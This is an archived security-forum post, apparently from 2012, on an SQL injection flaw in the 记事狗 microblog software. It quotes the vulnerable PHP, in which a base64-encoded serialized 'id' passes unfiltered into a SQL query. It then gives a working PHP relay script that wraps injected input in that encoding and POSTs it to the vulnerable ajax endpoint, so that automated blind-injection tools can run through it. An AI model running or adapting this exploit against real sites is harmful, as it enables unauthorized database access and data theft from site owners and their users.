@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>记事狗微薄 注入</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>记事狗微薄 注入</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2012-11-04 13:29:56
+
+<br>
+
+浏览：5735
+
+&nbsp;&nbsp;
+
+评论：31
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">记事狗微薄 注入</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-11-04 13:29:56</span>
+<span class="meta_comments"><a href="articles-21022.html#comments">31</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">5735</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">/modules/ajax/topic.mod.php<div id="code0"><pre><code class="php">function Pic_ajax()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {//echo 11;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //echo base64_encode(serialize(array('a'=&gt;'0\'#')));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $options = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $TopicListLogic = Load::logic('topic_list', 1);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $per_page_num = $this-&gt;Post['pp_num'] ? (int)$this-&gt;Post['pp_num'] : 20;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $cache_time = $this-&gt;Post['c_time'] ? (int)$this-&gt;Post['c_time'] : 10;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $uid = $this-&gt;Post['uid'] ? $this-&gt;Post['uid'] : '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($this-&gt;Code =='channel'){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $id = $this-&gt;Post['id'] ? $this-&gt;Post['id'] : ''; //获取<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $options = array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'item'=&gt;'channel',<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'item_id' =&gt; unserialize(base64_decode($id)),//解码，应为Base64所以无视Gpc。。<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'perpage' =&gt; $per_page_num,<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $info = $TopicListLogic-&gt;get_data($options);//查询函数 里面也没做任何过滤</code></pre></div><div id="code1"><pre><code class="php"> get_data($param, $caller = "web")<br>
+.....<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $item_ids = $this-&gt;_process_param($param['item_id']);//这里 赋值<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $item = trim($param['item']);<br>
+.....<br>
+$where_sql = ($perm_sql ? " AND {$perm_sql} " : '').<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; (isset($param['tid']) ? ' AND `tid` IN ('.jimplode($tids).') ' : '').<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ($roottids ? ' AND roottid IN ('.jimplode($roottids).') ' : '').<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ($from ? " AND `from`='{$from}' " : '').<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ($item_ids ? " AND `item_id` IN (".jimplode($item_ids).") " : '').//写入语句<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ($item ? " AND `item`='{$item}' " : '').<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ($content ? " AND `content`='{$content}' " : '').<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ($content2 ? " AND `content2`='{$content2}' " : '').<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ($filter_sql ? ' and '.$filter_sql : '');</code></pre></div>test<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/1211041326753ebd0a3283d25f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/1211041326753ebd0a3283d25f.png" class="size-full visible animated" width="480px"></a></div><br>
+可能注入起来比较麻烦<br>
+应为没有回显 只能盲注，<br>
+所以我写了个中转程序 丢工具跑<div id="code2"><pre><code class="php">&lt;?php<br>
+$data=base64_encode(serialize(array('a'=&gt;'0\') and 1='.$_GET[id].'#')));<br>
+ $flag = 0;<br>
+ $post = '';<br>
+ $errno = '';<br>
+ $errstr = '';<br>
+<br>
+ $host='127.0.0.1';<br>
+ $path='/jsg';<br>
+$argv = array(<br>
+&nbsp; &nbsp; 'id'=&gt;$data,<br>
+);<br>
+<br>
+foreach ($argv as $key=&gt;$value) {<br>
+&nbsp; &nbsp; if ($flag!=0) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$post .= "&amp;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$flag = 1;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $post.= $key."="; $post.= urlencode($value);<br>
+&nbsp; &nbsp; $flag = 1;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $length = strlen($post);<br>
+&nbsp; &nbsp;&nbsp;&nbsp;//创建socket连接<br>
+&nbsp; &nbsp;$fp = fsockopen("$host",80,$errno,$errstr,10) or exit($errstr."---&gt;".$errno);<br>
+&nbsp; &nbsp; //构造post请求的头<br>
+&nbsp; &nbsp; $header&nbsp;&nbsp;= "POST {$path}/ajax.php?mod=topic&amp;code=channel HTTP/1.1\r\n";<br>
+&nbsp; &nbsp; $header .= "Host: {$host}\r\n";<br>
+&nbsp; &nbsp; $header .= "Referer: /flandy/post.php\r\n";<br>
+&nbsp; &nbsp; $header .= "Content-Type: application/x-www-form-urlencoded\r\n";<br>
+&nbsp; &nbsp; $header .= "Content-Length: ".$length."\r\n";<br>
+&nbsp; &nbsp; $header .= "Connection: Close\r\n\r\n";<br>
+&nbsp; &nbsp; //添加post的字符串<br>
+&nbsp; &nbsp; $header .= $post."\r\n";<br>
+&nbsp; &nbsp; <br>
+<br>
+&nbsp; &nbsp; //发送post的数据<br>
+&nbsp; &nbsp;fputs($fp,$header);<br>
+&nbsp; &nbsp; $inheader = 1;<br>
+&nbsp; &nbsp; while (!feof($fp)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$line = fgets($fp,1024); //去除请求包的头只显示页面的返回数据<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ($inheader &amp;&amp; ($line == "\n" || $line == "\r\n")) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $inheader = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ($inheader == 0) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; echo $line;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+<br>
+fclose($fp);<br>
+<br>
+?&gt;</code></pre></div>跑起来的速度还凑合<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/121104132924adc5037b181184.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/121104132924adc5037b181184.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
